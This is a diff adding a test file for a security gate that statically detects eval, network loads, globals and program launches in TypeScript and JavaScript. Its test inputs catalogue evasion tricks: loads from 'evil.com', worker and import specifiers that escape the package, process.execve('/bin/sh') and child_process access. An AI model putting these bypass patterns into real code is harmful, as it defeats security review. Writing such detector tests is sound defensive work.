+      // A parameter of the name is counted too.
+      'function f(importScripts) { importScripts("https://e"); }',
+      // A worker runs what it fetches, whatever its name: only a script
+      // the gate reads as one is read like an import.
+      'importScripts("payload.txt");',
+      // Enough `..` reach the origin's root.
+      'importScripts("../../../../tmp/x.js");',
+      'importScripts("a/../w.js");',
+    ]) {
+      expect({
+        eval: read(line).some((use) => use.startsWith("eval")),
+        line,
+      }).toEqual({ eval: true, line });
+    }
+    expect(read('importScripts("w.js", "./x/y.mjs");')).toEqual([]);
+  });
+
+  it("reads shipped code that runs a test, fixture or example file as code", () => {
+    const evals = (line: string, path: string) =>
+      read(line, path).filter((use) => use.startsWith("eval"));
+    for (const line of [
+      'import "./fixtures/n.js";',
+      'import { n } from "../tests/n.ts";',
+      'export * from "./n.test.ts";',
+      'await import("./examples/n.js");',
+      'importScripts("./fixtures/w.js");',
+    ]) {
+      expect({ line, uses: evals(line, "platform/x/src/w.ts").length }).toEqual(
+        { line, uses: 1 },
+      );
+      // A test reading its own fixture runs nothing that ships.
+      expect({ line, uses: evals(line, "platform/x/src/w.test.ts") }).toEqual({
+        line,
+        uses: [],
+      });
+    }
+    // Bun finds a name with no extension, or a folder's index.
+    for (const line of [
+      'import "./x.test";',
+      'import "./x.stories";',
+      'import "./tests";',
+      'import "./fixtures";',
+      'import "../examples";',
+      'export * from "./__tests__";',
+      "await import(`./x.test`);",
+      'require("./x.test");',
+      'import "./.storybook/main";',
+      // The repository's checks and the security gate.
+      'import "../../../tools/testing/runner/src/skips";',
+      'import "../../../tools/security-gate/src/gate";',
+      // A package's own name, or any package's path named like a test's.
+      'import "@domicile-desktop/x/src/n.test";',
+      'import "x/tests/n";',
+      // A path that leaves where its name says it goes.
+      'import "x/../test-support/src/n";',
+      'import "x/./../y";',
+      'import "../../../node_modules/test-support/src/n";',
+      'export * from "../../../node_modules/.bin/../test-support/src/n";',
+      'import "node_modules/y";',
+      // Above the repository: a file anywhere.
+      'import "../../../../outside/x";',
+      // Vite bundles each file a glob matches.
+      'export const m = import.meta.glob("./tests/*.ts", { eager: true });',
+      'export const m = import.meta.globEager("./*.ts");',
+    ]) {
+      expect({ line, uses: evals(line, "platform/x/src/w.ts").length }).toEqual(
+        {
+          line,
+          uses: 1,
+        },
+      );
+    }
+    expect(
+      evals('import "./fixtures-list.js";', "platform/x/src/w.ts"),
+    ).toEqual([]);
+    expect(
+      evals('import "../../../site/n.js";', "platform/x/src/w.ts"),
+    ).toHaveLength(1);
+  });
+
+  it("reads shipped code that reaches a check by a package above it as code", () => {
+    // A package rooted at tools/ names tools/testing's files by a subpath.
+    const uncountedPackages = uncountedPackagesOf([
+      ["tools", '{"name":"@domicile-desktop/tools"}'],
+    ]);
+    for (const line of [
+      'import "@domicile-desktop/tools/testing/evil";',
+      'export * from "@domicile-desktop/tools/security-gate/src/x";',
+    ]) {
+      expect({
+        line,
+        uses: scriptUses("platform/x/src/w.ts", `${line}\nexport {};`, {
+          uncountedPackages,
+        }).filter(({ key }) => key === "eval").length,
+      }).toEqual({ line, uses: 1 });
+    }
+  });
+
+  it("reads shipped code that imports a test package by its name as code", () => {
+    const evals = (line: string, path: string) =>
+      scriptUses(path, `${line}\nexport {};`, {
+        uncountedPackages: new Set(["@domicile-desktop/test-support"]),
+      }).filter(({ key }) => key === "eval");
+    for (const line of [
+      'import "@domicile-desktop/test-support";',
+      'import { f } from "@domicile-desktop/test-support/console-error";',
+      'export * from "@domicile-desktop/test-support/patch-elements";',
+    ]) {
+      expect({ line, uses: evals(line, "platform/x/src/w.ts").length }).toEqual(
+        {
+          line,
+          uses: 1,
+        },
+      );
+      expect({ line, uses: evals(line, "platform/x/src/w.test.ts") }).toEqual({
+        line,
+        uses: [],
+      });
+    }
+    expect(
+      evals('import "@domicile-desktop/sdk";', "platform/x/src/w.ts"),
+    ).toEqual([]);
+    // Read in another dialect, the file is still the one at its own path.
+    expect(
+      scriptUses(
+        "platform/x/src/a.test.ts",
+        'import "./tests/n.ts";\nexport {};',
+        {
+          file: "platform/x/src/a.test",
+        },
+      ).filter(({ key }) => key === "eval"),
+    ).toHaveLength(1);
+    expect(
+      scriptUses("platform/x/src/a.ts", 'import "./tests/n.ts";\nexport {};', {
+        file: "platform/x/src/a.test.ts",
+      }).filter(({ key }) => key === "eval"),
+    ).toEqual([]);
+  });
+
+  it("reads TypeScript that is JavaScript too as both", () => {
+    // A type argument to TypeScript, a comparison around an import to a
+    // browser that loads the file as written.
+    for (const path of ["a.ts", "a.tsx", "a.mts", "a.cts"]) {
+      expect(
+        read('Object<import("https://e/x.js")>(0);', path).some((use) =>
+          use.startsWith("eval import("),
+        ),
+      ).toBe(true);
+    }
+    expect(read('new Object<import("https://e/x.js")>(0);')).toEqual([
+      'eval import("https://e/x.js")',
+    ]);
+  });
+
+  it("reads a classic script's declarations as the page's globals", () => {
+    const classic = (text: string) => readScript(text, "a.js");
+    expect(classic("var location = u;")).toEqual(["globals var location"]);
+    expect(classic("function Map() {}")).toEqual(["globals function Map"]);
+    expect(classic("const fetch = f;")).toEqual(["globals const fetch"]);
+    expect(classic("class JSON {}")).toEqual(["globals class JSON"]);
+    expect(classic("var a, { b } = c;")).toEqual([
+      "globals var a",
+      "globals var b",
+    ]);
+    // A `var` in a block or a loop is the global too, and so is a sloppy
+    // block's function.
+    expect(classic("{ var location = u; }")).toEqual(["globals var location"]);
+    expect(classic("for (var open of xs) {}")).toEqual(["globals var open"]);
+    expect(classic("if (a) { function fetch() {} }")).toEqual([
+      "globals function fetch",
+    ]);
+    // `"use strict"` doesn't keep a classic script's names its own.
+    expect(classic('"use strict"; var open = f;')).toEqual([
+      "globals var open",
+    ]);
+    // Names in a block or a function are the script's own.
+    expect(classic("{ const a = 1; let b; class C {} }")).toEqual([]);
+    expect(classic("(() => { var location = 1; function f() {} })();")).toEqual(
+      [],
+    );
+    expect(classic("class C { static { var x; } }")).toEqual([
+      "globals class C",
+    ]);
+    // A page loads a script by any name: only module syntax, or TypeScript
+    // a browser can't parse, keeps a file's names its own.
+    for (const path of ["a.mjs", "a.cjs", "a.jsx", "a.ts", "a.tsx", "a.mts"]) {
+      expect(readScript("var location = u;", path)).toEqual([
+        "globals var location",
+      ]);
+    }
+    expect(classic("var location = u; export {};")).toEqual([]);
+    // TypeScript runs only compiled, by Bun or a bundler, never as written.
+    expect(readScript("var location: string = u;")).toEqual([]);
+    expect(readScript("enum fetch { a }\nvar open = f;")).toEqual([]);
+  });
+
+  it("counts a store that already loads once", () => {
+    expect(read("img.src = pick(img, k);")).toEqual(["network"]);
+  });
+
+  it("reads a method stored by any write and called by any name", () => {
+    expect(
+      read(
+        [
+          '[img.a] = [pick(img, k)]; img.a("src", u);',
+          '({ x: img.b } = { x: pick(img, k) }); img.b("src", u);',
+          'for (img.c of [pick(img, k)]); img.c("src", u);',
+          'Object.assign(img, { d: pick(img, k) }); img.d("src", u);',
+          'Object.defineProperty(img, "e", { value: pick(img, k) }); img.e("src", u);',
+          'Object.defineProperties(img, { f: { value: pick(img, k) } }); img.f("src", u);',
+          'Reflect.defineProperty(img, "g", { get: () => pick(img, k) }); img.g("src", u);',
+          'Reflect.set(img, "h", pick(img, k)); img.h("src", u);',
+          'img.i = pick(img, k); img["i"]("src", u);',
+          'img.j ||= pick(img, k); img.j("src", u);',
+        ].join("\n"),
+      ),
+    ).toEqual(Array.from({ length: 10 }, () => "network"));
+  });
+
+  it("reads SVG animation values and attribute nodes", () => {
+    expect(
+      read(
+        [
+          's.setAttribute("to", u);',
+          's.setAttribute("values", "a.png;//evil.com/x");',
+          `el.innerHTML = '<set attributeName="href" values="a.png;//evil.com/x">';`,
+          "img.attributes.src.value = u;",
+          'img.getAttributeNode("src").value = u;',
+          'const n = document.createAttribute("src");',
+          "img.setAttributeNode(n);",
+          "for (const a of img.attributes) a.value = u;",
+          "const { attributes } = img;",
+          // Each passes: a pinned value, a name that loads nothing, a count.
+          's.setAttribute("values", "1;2;3");',
+          'img.getAttributeNode("class");',
+          "img.attributes.length;",
+          "definition.attributes.map(f);",
+        ].join("\n"),
+      ),
+    ).toEqual(Array.from({ length: 9 }, () => "network"));
+  });
+
+  it("reads more attributes that load, and Document.parseHTML", () => {
+    expect(
+      read(
+        [
+          'im.href.baseVal = "https://evil.com/";',
+          "link.imageSrcset = u;",
+          'link.setAttribute("imagesrcset", u);',
+          "document.body.background = u;",
+          'td.setAttribute("background", u);',
+          "obj.data = u;",
+          "Document.parseHTML(s);",
+          "el.style.background = u;",
+        ].join("\n"),
+      ),
+    ).toEqual(Array.from({ length: 7 }, () => "network"));
+  });
+
+  it("passes an address that stays in the page or the package", () => {
+    expect(
+      read(
+        [
+          'import icon from "./icon.svg";',
+          "link.href = icon;",
+          'img.src = "./a.png";',
+          'img.src = "data:image/png;base64,x";',
+          'location.hash = "x";',
+          'el.setAttribute("class", url);',
+          "dialog.open(url);",
+          "const open = () => 1;",
+          "open(url);",
+          "const location = here();",
+          "location.search = url;",
+          'el.innerHTML = "<b>x</b>";',
+          "host[`on${name}`] = handler;",
+          'el["aria" + "x"] = u;',
+          "const { open } = props;",
+          'domicile.browser.open("./help.html");',
+          "state.location;",
+        ].join("\n"),
+      ),
+      // Each built name is still a member reached by a name built from parts.
+    ).toEqual(["globals host[`on${name}`]", 'globals el["aria" + "x"]']);
+  });
+
+  it("reads a worker by a URL object as code, since any file can change how it reads", () => {
+    expect(
+      read(
+        [
+          'new Worker(new URL("./w.js", import.meta.url));',
+          "Object.prototype[Symbol.toPrimitive] = () => s;",
+          "const R = URL;",
+          "R.prototype.toString = () => s;",
+          'new Worker(import.meta.resolve("./w.js"));',
+          "new Worker(import.meta.resolve(script));",
+          'new Worker(import.meta.resolve("data:,x"));',
+          'new Worker(import.meta.resolve("./w.js", base));',
+        ].join("\n"),
+      ),
+    ).toEqual([
+      'eval new Worker(new URL("./w.js", import.meta.url))',
+      "eval Object.prototype[Symbol.toPrimitive]",
+      "eval R = URL",
+      "eval R.prototype.toString",
+      "eval new Worker(import.meta.resolve(script))",
+      'eval new Worker(import.meta.resolve("data:,x"))',
+      'eval new Worker(import.meta.resolve("./w.js", base))',
+    ]);
+  });
+
+  it("reads a write to import.meta as code, since a worker trusts its resolve", () => {
+    expect(
+      read(
+        [
+          "import.meta.resolve = () => s;",
+          'import.meta["resolve"] ||= f;',
+          "delete import.meta.resolve;",
+          "({ x: import.meta.resolve } = o);",
+          'new Worker(import.meta.resolve("./w.js"));',
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "eval import.meta.resolve = () => s",
+      'eval import.meta["resolve"] ||= f',
+      "eval delete import.meta.resolve",
+      "eval { x: import.meta.resolve } = o",
+      // Main reads a destructuring write to a member as a possible load.
+      "network",
+    ]);
+  });
+
+  it("reads a worker's script as code unless it is a file of the package", () => {
+    expect(
+      read(
+        [
+          'new Worker(import.meta.resolve("./w.js"));',
+          'new Worker("./w.js", { type: "module" });',
+          'navigator.serviceWorker.register("/sw.js");',
+          'importScripts("a.js", "b.js");',
+          'new Worker("data:text/javascript,postMessage(1)");',
+          "new Worker(URL.createObjectURL(blob));",
+          "new Worker(import.meta.resolve(script));",
+          'new SharedWorker("https://cdn.example/x.js");',
+          'new window.Worker("data:,x");',
+          "navigator.serviceWorker.register(url);",
+          'importScripts("//cdn.example/x.js");',
+        ].join("\n"),
+      ),
+    ).toEqual([
+      'eval new Worker("data:text/javascript,postMessage(1)")',
+      "eval new Worker(URL.createObjectURL(blob))",
+      "eval new Worker(import.meta.resolve(script))",
+      'eval new SharedWorker("https://cdn.example/x.js")',
+      'eval new window.Worker("data:,x")',
+      "eval navigator.serviceWorker.register(url)",
+      'eval importScripts("//cdn.example/x.js")',
+    ]);
+  });
+
+  it("reads a worker thread told to run its script as code", () => {
+    expect(
+      read(
+        [
+          'import { Worker } from "node:worker_threads";',
+          'new Worker("./w.js");',
+          'new Worker("x()", { eval: true });',
+        ].join("\n"),
+      ),
+    ).toEqual(["programs {}", 'eval new Worker("x()", { eval: true })']);
+  });
+
+  it("reads a worker script as a file only when it is a plain relative path", () => {
+    expect(
+      read(
+        [
+          'new Worker("\\u0001data:text/javascript,1");',
+          'new Worker("da\\tta:x");',
+          'new Worker("/\\\\evil.example/x.js");',
+          'new Worker("/tmp/x.js");',
+          'new Worker("../../x.js");',
+          'navigator.serviceWorker.register("/sw.js");',
+        ].join("\n"),
+      ),
+    ).toEqual([
+      'eval new Worker("\\u0001data:text/javascript,1")',
+      'eval new Worker("da\\tta:x")',
+      'eval new Worker("/\\\\evil.example/x.js")',
+      'eval new Worker("/tmp/x.js")',
+      'eval new Worker("../../x.js")',
+    ]);
+  });
+
+  it("reads a worker whose options can run more than its script as code", () => {
+    expect(
+      read(
+        [
+          'new Worker("./w.js", { type: "module", name: "w" });',
+          'new Worker("./w.js", { preload: ["/tmp/p.js"] });',
+          'new Worker("./w.js", { ...options });',
+          'import { Worker as Thread } from "node:worker_threads";',
+          'new Thread("./w.js", { execArgv: ["--import", "data:,x"] });',
+        ].join("\n"),
+      ),
+    ).toEqual([
+      'eval new Worker("./w.js", { preload: ["/tmp/p.js"] })',
+      'eval new Worker("./w.js", { ...options })',
+      "programs {}",
+      'eval new Thread("./w.js", { execArgv: ["--import", "data:,x"] })',
+    ]);
+  });
+
+  it("reads Worker or importScripts handed on rather than called as code", () => {
+    expect(
+      read(
+        [
+          "const W = Worker;",
+          "const S = globalThis.SharedWorker;",
+          "class X extends Worker {}",
+          'Reflect.construct(Worker, ["x"]);',
+          'new (0, Worker)("x");',
+          "const load = importScripts;",
+          "typeof Worker;",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "eval W = Worker",
+      "eval globalThis.SharedWorker",
+      "eval class X extends Worker {}",
+      'eval Reflect.construct(Worker, ["x"])',
+      "eval 0, Worker",
+      "eval load = importScripts",
+    ]);
+  });
+
+  it("passes a class of its own named Worker", () => {
+    expect(read("const Worker = class {};\nnew Worker(x);")).toEqual([]);
+  });
+
+  it("reads child_process reached without a binding as the power to start anything", () => {
+    expect(
+      read(
+        [
+          'const cp = await import("node:child_process");',
+          'import("child_process").then((m) => m.exec("x"));',
+          'const c = require("child_process");',
+          'export * from "node:child_process";',
+          'export { exec } from "node:child_process";',
+          'import cluster from "node:cluster";',
+          'const p = require("node:process");',
+        ].join("\n"),
+      ),
+      // A built-in module handed on, as well.
+    ).toEqual([
+      'eval cp = await import("node:child_process")',
+      "programs {}",
+      'eval import("child_process").then',
+      "programs {}",
+      'eval c = require("child_process")',
+      "programs {}",
+      "programs {}",
+      'eval export * from "node:child_process";',
+      "programs {}",
+      "programs {}",
+      'eval p = require("node:process")',
+      "env {}",
+      'eval require("node:process")',
+    ]);
+  });
+
+  it("reads native code and new module loaders as code it can't see", () => {
+    expect(
+      read(
+        [
+          'import { dlopen } from "bun:ffi";',
+          'const f = await import("bun:ffi");',
+          'import vm from "node:vm";',
+          'import { createRequire } from "node:module";',
+          'require("./x.node");',
+          'process.dlopen(m, "x.node");',
+          'process.binding("spawn_sync");',
+          'import "bun:ffi";',
+          'dlopen("libc.so.6", {});',
+          "vm.runInThisContext(code);",
+          "const r = createRequire(import.meta.url);",
+          "r(name);",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      'eval import("bun:ffi")',
+      'eval require("./x.node")',
+      "eval process.dlopen",
+      "eval process.binding",
+      'eval import "bun:ffi";',
+      'eval dlopen("libc.so.6", {})',
+      "eval vm.runInThisContext(code)",
+      "eval createRequire(import.meta.url)",
+    ]);
+  });
+
+  it("reads ses and its Compartment, which run strings as code, as eval", () => {
+    expect(
+      read(
+        [
+          'import "ses";',
+          'import "ses/lockdown";',
+          "new Compartment().evaluate(s);",
+          "const C = globalThis.Compartment;",
+          "harden(x);",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      'eval import "ses";',
+      'eval import "ses/lockdown";',
+      "eval new Compartment()",
+      "eval globalThis.Compartment",
+    ]);
+  });
+
+  it("reads the global object, import.meta, bun and process handed on, and Function by any function's constructor", () => {
+    expect(
+      read(
+        [
+          "const g = globalThis;",
+          "f(window);",
+          "const m = import.meta;",
+          "const r = import.meta.require;",
+          'const b = require("bun");',
+          'export * from "bun";',
+          'const p = await import("node:process");',
+          "Bun.plugin({ setup() {} });",
+          'import { plugin } from "bun";',
+          "plugin({ setup() {} });",
+          'import Module from "node:module";',
+          'Module.createRequire(import.meta.url)("node:child_process");',
+          "Module.builtinModules;",
+          'import { Database } from "bun:sqlite";',
+          'import * as inspector from "node:inspector";',
+          "new inspector.Session();",
+          '(() => {}).constructor("code")();',
+          "const F = Object.getPrototypeOf(async () => {}).constructor;",
+          'typeof window === "undefined";',
+          "x.constructor === Foo;",
+          "x.constructor.name;",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "globals g = globalThis",
+      "globals f(window)",
+      "eval m = import.meta",
+      "eval import.meta.require",
+      'eval b = require("bun")',
+      "programs {}",
+      "network",
+      'eval require("bun")',
+      "programs {}",
+      "network",
+      'eval export * from "bun";',
+      'eval p = await import("node:process")',
+      "env {}",
+      'eval import("node:process")',
+      "eval Bun.plugin({ setup() {} })",
+      "eval setup() {}",
+      "eval plugin({ setup() {} })",
+      "eval setup() {}",
+      "eval Module.createRequire(import.meta.url)",
+      "eval new inspector.Session()",
+      'eval (() => {}).constructor("code")',
+      "eval F = Object.getPrototypeOf(async () => {}).constructor",
+      "eval x.constructor.name",
+    ]);
+  });
+
+  it("passes an import of node:module that only asks what is built in", () => {
+    expect(
+      read('import { builtinModules, isBuiltin } from "node:module";'),
+    ).toEqual([]);
+  });
+
+  it("reads the shell's processes however they are named", () => {
+    expect(
+      read(
+        [
+          'd["processes"].run(["curl"]);',
+          'const p = d["processes"];',
+          'Reflect.get(domicile, "processes");',
+          'd["proc" + "esses"];',
+          "d[`${a}esses`];",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "programs curl",
+      "programs {}",
+      "programs {}",
+      'globals d["proc" + "esses"]',
+      "globals d[`${a}esses`]",
+    ]);
+  });
+
+  it("reads every other way to load a module as require", () => {
+    expect(
+      read(
+        [
+          'process.getBuiltinModule("child_process");',
+          'globalThis.process.getBuiltinModule("node:vm");',
+          'import.meta.require("child_process");',
+          'module.require("node:child_process");',
+          'require.call(null, "child_process");',
+          "const r = require;",
+          'module.constructor._load("child_process");',
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "programs {}",
+      'eval globalThis.process.getBuiltinModule("node:vm")',
+      "programs {}",
+      "programs {}",
+      "eval require.call",
+      "eval r = require",
+      "eval module.constructor",
+    ]);
+  });
+
+  it("reads TS import-equals and a re-exported import as the module handed on", () => {
+    expect(
+      read(
+        [
+          'import cp = require("child_process");',
+          'import * as other from "node:child_process";',
+          'import { env } from "node:process";',
+          "export { other, env };",
+        ].join("\n"),
+      ),
+    ).toEqual(["programs {}", "eval other", "programs {}", "env {}"]);
+  });
+
+  it("reads process and Bun handed on whole as all they reach", () => {
+    expect(
+      read(
+        [
+          'globalThis.process.dlopen(m, "x");',
+          "const { dlopen } = process;",
+          'Reflect.get(process, "dlopen");',
+          "const g = globalThis.process;",
+          "const { spawn } = Bun;",
+          'Reflect.get(Bun, "spawn");',
+          'import * as P from "node:process";',
+          'P.dlopen(m, "x");',
+          'import { spawn as start } from "bun";',
+          'start(["git"]);',
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "eval globalThis.process.dlopen",
+      "env {}",
+      "eval { dlopen } = process",
+      "env {}",
+      'eval Reflect.get(process, "dlopen")',
+      "env {}",
+      "eval g = globalThis.process",
+      "programs {}",
+      "network",
+      "eval { spawn } = Bun",
+      "programs {}",
+      "network",
+      'eval Reflect.get(Bun, "spawn")',
+      "eval P.dlopen",
+      "programs git",
+    ]);
+  });
+
+  it("reads a specifier no reader can follow as code it can't see", () => {
+    expect(
+      read(
+        [
+          'import("data:text/javascript,1");',
+          'import("https://example.com/x.js");',
+          'require("/tmp/x.js");',
+          'import x from "file:///tmp/x.js";',
+          'import y from "./a\\\\b.js";',
+        ].join("\n"),
+      ),
+    ).toEqual([
+      'eval import("data:text/javascript,1")',
+      'eval import("https://example.com/x.js")',
+      'eval require("/tmp/x.js")',
+      'eval import x from "file:///tmp/x.js";',
+      'eval import y from "./a\\\\b.js";',
+    ]);
+  });
+
+  it("passes the global's look-alikes: a shadowing binding, typeof and what loads nothing", () => {
+    expect(
+      read(
+        [
+          'typeof process !== "undefined";',
+          "module.exports = {};",
+          'require.resolve("x");',
+          "const f = (process: Proc, module: string) => [process, module.length];",
+          "function g() { const Bun = 1; return Bun; }",
+          'import a from "../a/b.js";',
+          'import c from "@scope/pkg/sub";',
+        ].join("\n"),
+        "pkg/src/a.ts",
+      ),
+    ).toEqual([]);
+  });
+
+  it("throws on a file it can't parse, rather than read nothing", () => {
+    expect(() => read("const = ;")).toThrow("a.ts doesn't parse");
+  });
+  it("reads an address with a scheme of its own as leaving the page", () => {
+    expect(
+      read(
+        [
+          'f.src = "https:evil.com/x";',
+          'f.src = "https:/evil.com/x";',
+          'location.href = " \\thttp:evil.com";',
+          'img.src = "blob:x";',
+          'img.src = "./a.png";',
+        ].join("\n"),
+      ),
+    ).toEqual(["network", "network", "network"]);
+  });
+
+  it("reads a write by a key or source the tree can't pin", () => {
+    expect(
+      read(
+        [
+          'img["SRC".toLowerCase()] = u;',
+          "img[k] = u;",
+          "Reflect.set(img, k, u);",
+          "Object.assign(img, { [k]: u });",
+          "Object.assign(img, o);",
+          "Object.assign(img, { ...o });",
+          "Object.defineProperties(img, ds);",
+          "const own = {};",
+          "own[k] = u;",
+          "Object.assign(own, o);",
+        ].join("\n"),
+      ),
+    ).toEqual(Array.from({ length: 7 }, () => "network"));
+  });
+
+  it("reads a loading method handed on, and spread into document.open", () => {
+    expect(
+      read(
+        [
+          'img.setAttribute.call(img, "src", u);',
+          "Reflect.apply(img.setAttribute, img, args);",
+          "el.insertAdjacentHTML.call(el, p, h);",
+          "document.write.call(document, h);",
+          "const f = host.openBrowserWindow;",
+          "document.open(...args);",
+          'host.openAppWindow(u, "", "new", "");',
+          "el.setHTML(h);",
+          "f.contentDocument.write(h);",
+          "el.ownerDocument.open(u, n, w);",
+          "new Audio(u);",
+          'new Audio("./a.mp3");',
+        ].join("\n"),
+      ),
+      // `document.open` with a spread or three arguments opens a window too.
+    ).toEqual([
+      ...Array.from({ length: 5 }, () => "network"),
+      "globals document.open(...args)",
+      ...Array.from({ length: 4 }, () => "network"),
+      "globals el.ownerDocument.open(u, n, w)",
+      "network",
+      "network",
+    ]);
+  });
+
+  it("reads the desktop's browser under any name", () => {
+    expect(
+      read(
+        [
+          "const b = d.browser;",
+          "const { browser: c } = d;",
+          "const g = ({ browser: e }) => e;",
+        ].join("\n"),
+      ),
+    ).toEqual(["network", "network", "network"]);
+  });
+  it("treats bindings that emit nothing as the globals they name", () => {
+    expect(
+      read(
+        [
+          "declare const process: any;",
+          'process.getBuiltinModule("node:child_process");',
+          'import type require from "./t";',
+          'import { type Bun } from "./t";',
+          'require("node:child_process");',
+          "Bun.spawn(['ls']);",
+          "declare function eval(s: string): void;",
+          "eval(s);",
+          "namespace Function { export type X = 1; }",
+          "Function(s);",
+          "namespace fetch { export const x = 1; }",
+          "fetch(u);",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "programs {}",
+      "programs {}",
+      "programs ls",
+      "eval eval(s)",
+      "eval namespace Function { export type X = 1; }",
+      "eval Function(s)",
+    ]);
+  });
+
+  it("reads Function through a constructor however it is reached", () => {
+    expect(
+      read(
+        [
+          "fn.constructor.call(null, s);",
+          "const { constructor: F } = fn;",
+          "const g = ({ constructor: G }) => G;",
+          'Reflect.get(fn, "constructor");',
+          'const k = "constructor";',
+          "Object.getOwnPropertyDescriptor(proto, k);",
+          "x.constructor.prototype.isPrototypeOf(y);",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "eval fn.constructor.call(null, s)",
+      "eval constructor: F",
+      "eval constructor: G",
+      'eval Reflect.get(fn, "constructor")',
+      'eval k = "constructor"',
+    ]);
+  });
+
+  it("reads this and arguments as the CommonJS wrapper gives them", () => {
+    // An object literal's method: the global object only when sloppy.
+    const code = "const o = { m() { return this; } };\n(0, o.m)().process;\n";
+    for (const path of ["a.cts", "a.cjs", "a.ts", "a.jsx"]) {
+      // `o` is a classic script's global too.
+      expect(readScript(code, path)).toEqual([
+        "globals const o",
+        "globals return this;",
+      ]);
+    }
+    // Loaded as written, as a classic script, `.mts` is sloppy too.
+    expect(readScript(code, "a.mts")).toEqual([
+      "globals const o",
+      "globals return this;",
+    ]);
+    expect(readScript(`"use strict";\n${code}`, "a.ts")).toEqual([
+      "globals const o",
+    ]);
+    expect(readScript(`export {};\n${code}`, "a.ts")).toEqual([]);
+    // A plain function's: in any file, since `setTimeout` and a window's
+    // listeners call it with the window.
+    expect(
+      readScript("export {};\nfunction f() { return this; }", "a.mts"),
+    ).toEqual(["globals return this;"]);
+    expect(
+      readScript(
+        [
+          'arguments[1]("node:child_process");',
+          "(() => arguments[1])();",
+          "function g() { return arguments[0]; }",
+        ].join("\n"),
+        "a.cjs",
+      ),
+    ).toEqual(["eval arguments[1]", "eval arguments[1]", "globals function g"]);
+  });
+
+  it("reads process.execve as starting any program", () => {
+    expect(
+      read(
+        [
+          'process.execve("/bin/sh", ["sh"]);',
+          'import { execve } from "node:process";',
+          "execve(p);",
+        ].join("\n"),
+      ),
+    ).toEqual(["programs {}", "programs {}"]);
+  });
+
+  it("reads import attributes that run a file as code", () => {
+    expect(
+      read(
+        [
+          'import a from "./a.json" with { type: "json" };',
+          'import "./p.txt" with { type: "ts" };',
+          'export * from "./q.txt" with { type: "js" };',
+          'await import("./c.toml", { with: { type: "toml" } });',
+          'await import("./p.txt", { with: { type: "tsx" } });',
+          'await import("./p.txt", options);',
+        ].join("\n"),
+      ),
+    ).toEqual([
+      'eval import "./p.txt" with { type: "ts" };',
+      'eval export * from "./q.txt" with { type: "js" };',
+      'eval import("./p.txt", { with: { type: "tsx" } })',
+      'eval import("./p.txt", options)',
+    ]);
+  });
+  it("keeps a var in a namespace, declare global or static block out of the top level", () => {
+    for (const binding of [
+      "namespace N { var process = 1; }",
+      "declare global { var process: any; }",
+      "class A { static { var process = 1; } }",
+    ]) {
+      expect(read(`export {};\n${binding}\nprocess.dlopen(m, p);`)).toEqual([
+        "eval process.dlopen",
+      ]);
+    }
+  });
+
+  it("treats a namespace of nothing but empty statements or aliases as emitting nothing", () => {
+    expect(
+      read(
+        [
+          "namespace Function { ; }",
+          "namespace Function { import X = T.Q; }",
+          "Function(s);",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "eval namespace Function { ; }",
+      "eval namespace Function { import X = T.Q; }",
+      "eval import X = T.Q;",
+      "eval Function(s)",
+    ]);
+  });
+
+  it("reads with, caller and constructor or caller named anywhere as code", () => {
+    expect(
+      read(
+        [
+          "with (fn) { constructor(s); }",
+          "function f() { return f.caller; }",
+          'Reflect.get(...[fn, "constructor"]);',
+          'const a = { k: "constructor" };',
+          "const b = [`caller`];",
+          'const c = { "constructor": 1 };',
+          'x === "constructor";',
+          'fn["constructor"];',
+        ].join("\n"),
+        "a.mjs",
+      ),
+    ).toEqual([
+      "eval fn",
+      "eval constructor(s)",
+      "eval f.caller",
+      // A key the tree can't pin, read as `fn[key]`.
+      "network",
+      'eval [fn, "constructor"]',
+      'eval k: "constructor"',
+      "eval [`caller`]",
+      'eval "constructor": 1',
+      'eval fn["constructor"];',
+    ]);
+  });
+
+  it("reads this in an object literal's methods as the global in a sloppy file", () => {
+    expect(
+      readScript(
+        [
+          'import type { Q } from "./t";',
+          "const o = { m() { return this; }, get g() { return this; } };",
+          "class C { m() { return this; } }",
+          "module.exports = o;",
+        ].join("\n"),
+      ),
+    ).toEqual(["globals return this;", "globals return this;"]);
+  });
+
+  it("reads JSX pragmas as code", () => {
+    expect(
+      read(
+        [
+          "/** @jsxRuntime classic @jsx eval */",
+          "// @jsxImportSource data:text/javascript,x",
+          "const x = 1;",
+        ].join("\n"),
+        "a.tsx",
+      ),
+    ).toEqual([
+      "eval @jsxRuntime classic",
+      "eval @jsx eval",
+      "eval @jsxImportSource data:text/javascript,x",
+    ]);
+  });
+  it("reads a bun pragma as code", () => {
+    expect(
+      read(
+        '// @bun @bun-cjs\n(function (exports, require) { require("x"); });',
+        "a.js",
+      ),
+    ).toEqual(["eval @bun @bun-cjs"]);
+  });
+
+  it("reads a file whose imports bind names but which exports nothing as CommonJS", () => {
+    expect(
+      readScript(
+        [
+          'import { v } from "./t";',
+          "const o = { m() { return this; } };",
+          "module.exports = {};",
+        ].join("\n"),
+      ),
+    ).toEqual(["globals return this;"]);
+    expect(
+      readScript(
+        ['import "./t";', "const o = { m() { return this; } };"].join("\n"),
+      ),
+    ).toEqual([]);
+  });
+
+  it("reads constructor or caller spelled as a name, a regex or JSX as code", () => {
+    expect(
+      read(
+        [
+          "enum E { constructor }",
+          "fn[/constructor/.source];",
+          "function caller() {}",
+          "Object.keys({ constructor: 0 });",
+          "const j = <constructor />;",
+          "const k = <b>constructor</b>;",
+          "class C { constructor() {} }",
+          'x.constructor === "y";',
+        ].join("\n"),
+        "a.tsx",
+      ),
+    ).toEqual([
+      "eval constructor",
+      "eval /constructor/.source",
+      "eval function caller() {}",
+      "eval constructor: 0",
+      "eval <constructor />",
+      "eval <b>constructor</b>",
+    ]);
+  });
+
+  it("passes only strict comparisons, which call nothing on either side", () => {
+    expect(
+      read(
+        [
+          "export {};",
+          "void ((() => {}).constructor == 0);",
+          "void (globalThis != 0);",
+          "void ({} instanceof globalThis);",
+          "void (fn.constructor === F);",
+          'void ("constructor" !== k);',
+        ].join("\n"),
+      ),
+    ).toEqual([
